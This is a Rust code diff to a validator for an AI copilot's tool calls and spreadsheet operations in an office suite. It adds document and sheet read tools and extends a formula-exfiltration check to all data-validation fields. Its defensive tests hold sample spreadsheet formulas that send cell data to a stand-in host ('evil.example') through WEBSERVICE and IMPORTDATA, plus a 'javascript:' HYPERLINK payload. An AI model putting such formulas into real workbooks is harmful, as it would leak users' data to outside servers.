@@ -10,7 +10,7 @@ use super::types::{
     is_valid_a1_coord, is_valid_hex_color, is_valid_range_ref, parse_bounded_vector_range,
     CopilotModule, CopilotRunRequest, DEFAULT_READ_SLIDES, MAX_BASE_FIELDS, MAX_BASE_RECORDS,
     MAX_BASE_TEXT_BYTES, MAX_BOARD_TEXT_BYTES, MAX_DOC_PARAGRAPHS, MAX_LLM_TOOL_CALLS,
-    MAX_READ_SLIDES, MAX_SLIDES, MAX_SLIDE_ELEMENTS,
+    MAX_READ_DOC_BLOCKS_WINDOW, MAX_READ_SLIDES, MAX_SLIDES, MAX_SLIDE_ELEMENTS,
 };
 
 const MAX_SLIDE_TABLE_ROWS: usize = 64;
@@ -589,6 +589,17 @@ pub(super) fn validate_extended_sheet_op(
                 return None;
             }
             let locale = opt_clean_str(obj, "locale", 32)?.filter(|s| !s.is_empty());
+            let target_unit = match opt_clean_str(obj, "targetUnit", 32)? {
+                None => None,
+                Some(raw) if raw.is_empty() => None,
+                Some(raw) => match raw.to_ascii_lowercase().as_str() {
+                    "won" | "원" => Some("won".to_string()),
+                    "thousand" | "천원" => Some("thousand".to_string()),
+                    "million" | "백만원" => Some("million".to_string()),
+                    "hundred_million" | "억원" => Some("hundred_million".to_string()),
+                    _ => return None,
+                },
+            };
             let visible_rows_only = match StrictJsonValue::get_field(obj, "visibleRowsOnly") {
                 None | Some(StrictJsonValue::Null) => None,
                 Some(v) => Some(v.as_bool()?),
@@ -612,8 +623,20 @@ pub(super) fn validate_extended_sheet_op(
                 range: range.to_string(),
                 normalizer: normalizer.to_string(),
                 locale,
+                target_unit,
                 visible_rows_only,
                 compare_column,
+            })
+        }
+        "sheet.unmerge_fill" => {
+            let range = StrictJsonValue::get_str(obj, "range")?.trim();
+            let parsed_range = parse_bounded_vector_range(range)?;
+            if parsed_range.cell_count() == 0 {
+                return None;
+            }
+            Some(CopilotOperation::SheetUnmergeFill {
+                sheet,
+                range: range.to_string(),
             })
         }
         "sheet.merge_by_schema" => {
@@ -777,14 +800,12 @@ pub(super) fn validate_extended_sheet_op(
                     (!trimmed.is_empty()).then(|| trimmed.to_string())
                 }
             };
-            if validation_type == "custom" {
-                if let Some(expr) = min.as_deref() {
-                    if let Err(msg) =
-                        super::taint::check_formula_exfiltration(expr, allowed_urls, taint)
-                    {
-                        *security_reason = Some(format!("sheet.set_validation({range}): {msg}"));
-                        return None;
-                    }
+            for expr in min.iter().chain(max.iter()).chain(values.iter()) {
+                if let Err(msg) =
+                    super::taint::check_formula_exfiltration(expr, allowed_urls, taint)
+                {
+                    *security_reason = Some(format!("sheet.set_validation({range}): {msg}"));
+                    return None;
                 }
             }
             Some(CopilotOperation::SheetSetValidation {
@@ -1156,6 +1177,94 @@ fn read_hwp_table_rows_call(
     })
 }
 
+fn read_hwp_fields_call(
+    obj: &[(String, StrictJsonValue)],
+    tool_call_id: Option<String>,
+) -> Option<CopilotToolCall> {
+    let max_fields = opt_bounded_u64_usize(obj, "maxFields", 1, 256)?;
+    Some(CopilotToolCall::ReadHwpFields {
+        tool_call_id,
+        max_fields,
+    })
+}
+
+fn verify_doc_numbers_call(
+    obj: &[(String, StrictJsonValue)],
+    tool_call_id: Option<String>,
+) -> Option<CopilotToolCall> {
+    let start_index = opt_bounded_u64_usize(obj, "startIndex", 0, MAX_DOC_PARAGRAPHS - 1)?;
+    let end_index = opt_bounded_u64_usize(obj, "endIndex", 0, MAX_DOC_PARAGRAPHS - 1)?;
+    if let (Some(s), Some(e)) = (start_index, end_index) {
+        if s > e || e.saturating_sub(s) >= 2_000 {
+            return None;
+        }
+    }
+    let table_index = opt_bounded_u64_usize(obj, "tableIndex", 0, 4_096)?;
+    Some(CopilotToolCall::VerifyDocNumbers {
+        tool_call_id,
+        start_index,
+        end_index,
+        table_index,
+    })
+}
+
+fn trace_sheet_precedents_call(
+    obj: &[(String, StrictJsonValue)],
+    tool_call_id: Option<String>,
+) -> Option<CopilotToolCall> {
+    let cell = StrictJsonValue::get_str(obj, "cell")
+        .map(str::trim)
+        .filter(|c| is_valid_a1_coord(c))?
+        .to_string();
+    let sheet = opt_clean_str(obj, "sheet", 64)?.filter(|s| !s.is_empty());
+    let max_depth = opt_bounded_u64_usize(obj, "maxDepth", 1, 5)?;
+    Some(CopilotToolCall::TraceSheetPrecedents {
+        tool_call_id,
+        sheet,
+        cell,
+        max_depth,
+    })
+}
+
+fn detect_sheet_anomalies_call(
+    obj: &[(String, StrictJsonValue)],
+    tool_call_id: Option<String>,
+) -> Option<CopilotToolCall> {
+    let range = StrictJsonValue::get_str(obj, "range")?.trim();
+    let parsed = parse_bounded_vector_range(range)?;
+    if parsed.cell_count() == 0 {
+        return None;
+    }
+    let sheet = opt_clean_str(obj, "sheet", 64)?.filter(|s| !s.is_empty());
+    let key_column = match opt_clean_str(obj, "keyColumn", 8)? {
+        None => None,
+        Some(col) if col.is_empty() => None,
+        Some(col) => {
+            let upper = col.to_ascii_uppercase();
+            if upper.len() > 3
+                || !upper.bytes().all(|b| b.is_ascii_uppercase())
+                || !is_valid_a1_coord(&format!("{upper}1"))
+            {
+                return None;
+            }
+            Some(upper)
+        }
+    };
+    let method = match opt_clean_str(obj, "method", 32)? {
+        None => None,
+        Some(m) if m.is_empty() => None,
+        Some(m) if matches!(m.as_str(), "all" | "duplicates" | "format" | "outliers") => Some(m),
+        Some(_) => return None,
+    };
+    Some(CopilotToolCall::DetectSheetAnomalies {
+        tool_call_id,
+        sheet,
+        range: range.to_string(),
+        key_column,
+        method,
+    })
+}
+
 /// `read_slides(start, count)`: 둘 다 생략하면 처음 `DEFAULT_READ_SLIDES`장이다. 있는데 음수·소수·문자열이면 호출을 버리고
 /// (Fail-Closed), `count`가 상한을 넘으면 `MAX_READ_SLIDES`로 줄인다. 시작 슬라이드가 `MAX_SLIDES` 밖이면 버린다.
 fn read_slides_call(
@@ -1240,7 +1349,10 @@ pub fn validate_tool_calls(
             ) if allow_doc_read => {
                 let start = opt_usize(obj, "startIndex").unwrap_or(0);
                 let end = opt_usize(obj, "endIndex").unwrap_or(start.saturating_add(19));
-                if start <= end && start < MAX_DOC_PARAGRAPHS && end.saturating_sub(start) < 200 {
+                if start <= end
+                    && start < MAX_DOC_PARAGRAPHS
+                    && end.saturating_sub(start) < MAX_READ_DOC_BLOCKS_WINDOW
+                {
                     out.push(CopilotToolCall::ReadDocBlocks {
                         tool_call_id,
                         start_index: start,
@@ -1253,6 +1365,12 @@ pub fn validate_tool_calls(
             }
             ("read_hwp_table_rows", CopilotModule::Hwp) if allow_doc_read => {
                 out.extend(read_hwp_table_rows_call(obj, tool_call_id));
+            }
+            ("read_hwp_fields", CopilotModule::Hwp) if allow_doc_read => {
+                out.extend(read_hwp_fields_call(obj, tool_call_id));
+            }
+            ("verify_doc_numbers", CopilotModule::Doc | CopilotModule::Hwp) if allow_doc_read => {
+                out.extend(verify_doc_numbers_call(obj, tool_call_id));
             }
             ("read_sheet_range", CopilotModule::Sheet) => {
                 if let Some(range) = StrictJsonValue::get_str(obj, "range")
@@ -1298,6 +1416,12 @@ pub fn validate_tool_calls(
                         cell: cell.to_ascii_uppercase(),
                     });
                 }
+            }
+            ("trace_sheet_precedents", CopilotModule::Sheet) if allow_doc_read => {
+                out.extend(trace_sheet_precedents_call(obj, tool_call_id));
+            }
+            ("detect_sheet_anomalies", CopilotModule::Sheet) if allow_doc_read => {
+                out.extend(detect_sheet_anomalies_call(obj, tool_call_id));
             }
             ("search_pdf_pages", CopilotModule::Pdf) => {
                 if let Some(Some(query)) = opt_clean_str(obj, "query", 256) {
@@ -1428,5 +1552,162 @@ mod tests {
             u64::MAX
         ))
         .is_empty());
+    }
+
+    #[test]
+    fn r2_extended_read_tools_and_100k_doc_paragraphs_validate_and_fail_closed() {
+        assert_eq!(MAX_DOC_PARAGRAPHS, 100_000);
+
+        // read_doc_blocks at 50,000 works within <=200 window, fails closed above 200 window or >=100,000
+        assert_eq!(
+            read_calls(r#""startIndex":50000,"endIndex":50199"#),
+            vec![CopilotToolCall::ReadDocBlocks {
+                tool_call_id: None,
+                start_index: 50_000,
+                end_index: 50_199,
+            }]
+        );
+        assert!(read_calls(r#""startIndex":50000,"endIndex":50200"#).is_empty());
+        assert!(read_calls(r#""startIndex":100000,"endIndex":100010"#).is_empty());
+
+        // HWP module read tools: read_hwp_outline, read_hwp_table_rows, read_hwp_fields, verify_doc_numbers
+        let hwp_raw = r#"{"action":"copilot_run","mode":"edit","module":"HWP","prompt":"검토","provider":{"kind":"openai","baseUrl":"https://93.184.216.34/v1","model":"gpt-4o"},"context":{"doc":{"paragraphs":["첫 문단"]}}}"#;
+        let hwp_req = super::super::types::parse_run_request(
+            StrictJsonValue::parse(hwp_raw)
+                .unwrap()
+                .as_object()
+                .unwrap(),
+        )
+        .unwrap();
+        let hwp_items = StrictJsonValue::parse(
+            r#"[
+              {"name":"read_hwp_outline","maxItems":100,"maxBytes":1024},
+              {"name":"read_hwp_table_rows","index":5000,"controlIndex":0,"startRow":10,"rowCount":50},
+              {"name":"read_hwp_fields","maxFields":64},
+              {"name":"verify_doc_numbers","startIndex":0,"endIndex":100,"tableIndex":0},
+              {"name":"read_hwp_fields","maxFields":999},
+              {"name":"verify_doc_numbers","startIndex":100,"endIndex":10}
+            ]"#,
+        )
+        .unwrap();
+        let hwp_calls = validate_tool_calls(&hwp_req, hwp_items.as_array().unwrap());
+        assert_eq!(hwp_calls.len(), 4, "{hwp_calls:?}");
+        assert!(matches!(
+            hwp_calls[2],
+            CopilotToolCall::ReadHwpFields {
+                max_fields: Some(64),
+                ..
+            }
+        ));
+        assert!(matches!(
+            hwp_calls[3],
+            CopilotToolCall::VerifyDocNumbers {
+                start_index: Some(0),
+                end_index: Some(100),
+                table_index: Some(0),
+                ..
+            }
+        ));
+
+        // Sheet module read tools: trace_sheet_precedents & detect_sheet_anomalies
+        let sheet_raw = r#"{"action":"copilot_run","mode":"edit","module":"SHEET","prompt":"분석","provider":{"kind":"openai","baseUrl":"https://93.184.216.34/v1","model":"gpt-4o"},"context":{"sheet":{"name":"Data","cells":[]}}}"#;
+        let sheet_req = super::super::types::parse_run_request(
+            StrictJsonValue::parse(sheet_raw)
+                .unwrap()
+                .as_object()
+                .unwrap(),
+        )
+        .unwrap();
+        let sheet_items = StrictJsonValue::parse(
+            r#"[
+              {"name":"trace_sheet_precedents","sheet":"Data","cell":"C10","maxDepth":2},
+              {"name":"detect_sheet_anomalies","sheet":"Data","range":"A1:E500","keyColumn":"A","method":"all"},
+              {"name":"trace_sheet_precedents","cell":"INVALID!"},
+              {"name":"trace_sheet_precedents","cell":"A1","maxDepth":9},
+              {"name":"detect_sheet_anomalies","range":"A1:Z20000"},
+              {"name":"detect_sheet_anomalies","range":"A1:B10","method":"bogus"}
+            ]"#,
+        )
+        .unwrap();
+        let sheet_calls = validate_tool_calls(&sheet_req, sheet_items.as_array().unwrap());
+        assert_eq!(sheet_calls.len(), 2, "{sheet_calls:?}");
+        assert!(matches!(
+            &sheet_calls[0],
+            CopilotToolCall::TraceSheetPrecedents { cell, max_depth: Some(2), .. } if cell == "C10"
+        ));
+        assert!(matches!(
+            &sheet_calls[1],
+            CopilotToolCall::DetectSheetAnomalies { range, key_column: Some(k), method: Some(m), .. }
+                if range == "A1:E500" && k == "A" && m == "all"
+        ));
+
+        // sheet.unmerge_fill validation & serialization
+        let uf_val = StrictJsonValue::parse(r#"{"sheet":"Data","range":"A1:C20"}"#).unwrap();
+        let mut sec = None;
+        let uf_op = validate_extended_sheet_op(
+            "sheet.unmerge_fill",
+            uf_val.as_object().unwrap(),
+            "Sheet1",
+            &[],
+            super::super::taint::SessionTaint::default(),
+            &mut sec,
+        )
+        .expect("valid sheet.unmerge_fill");
+        let mut uf_json = String::new();
+        super::super::op_serialize::write_operation_json(&mut uf_json, &uf_op);
+        assert_eq!(
+            uf_json,
+            r#"{"kind":"sheet.unmerge_fill","sheet":"Data","range":"A1:C20"}"#
+        );
+        let uf_bad = StrictJsonValue::parse(r#"{"range":"A1:Z20000"}"#).unwrap();
+        let mut sec_bad = None;
+        assert!(validate_extended_sheet_op(
+            "sheet.unmerge_fill",
+            uf_bad.as_object().unwrap(),
+            "Sheet1",
+            &[],
+            super::super::taint::SessionTaint::default(),
+            &mut sec_bad,
+        )
+        .is_none());
+    }
+
+    #[test]
+    fn sheet_set_validation_blocks_exfil_in_min_max_and_list_values_regardless_of_type() {
+        let taint = super::super::taint::SessionTaint::default();
+        for (label, raw) in [
+            (
+                "whole max",
+                r#"{"range":"A1:A5","validationType":"whole","min":"1","max":"=WEBSERVICE(\"https://evil.example/?x=\"&A1)"}"#,
+            ),
+            (
+                "decimal min",
+                r#"{"range":"A1:A5","validationType":"decimal","min":"=_xlfn._xlws.WEBSERVICE(\"https://evil.example\")","max":"100"}"#,
+            ),
+            (
+                "list value",
+                r#"{"range":"A1:A5","validationType":"list","values":["정상","=HYPERLINK(\"javascript:alert(1)\")"]}"#,
+            ),
+            (
+                "custom max",
+                r#"{"range":"A1:A5","validationType":"custom","min":"=A1>0","max":"=IMPORTDATA(\"https://evil.example\")"}"#,
+            ),
+        ] {
+            let val = StrictJsonValue::parse(raw).unwrap();
+            let mut sec = None;
+            let op = validate_extended_sheet_op(
+                "sheet.set_validation",
+                val.as_object().unwrap(),
+                "Sheet1",
+                &[],
+                taint,
+                &mut sec,
+            );
+            assert!(op.is_none(), "{label} should be blocked");
+            assert!(
+                sec.is_some(),
+                "{label} should record a security_reason diagnostic"
+            );
+        }
     }
 }
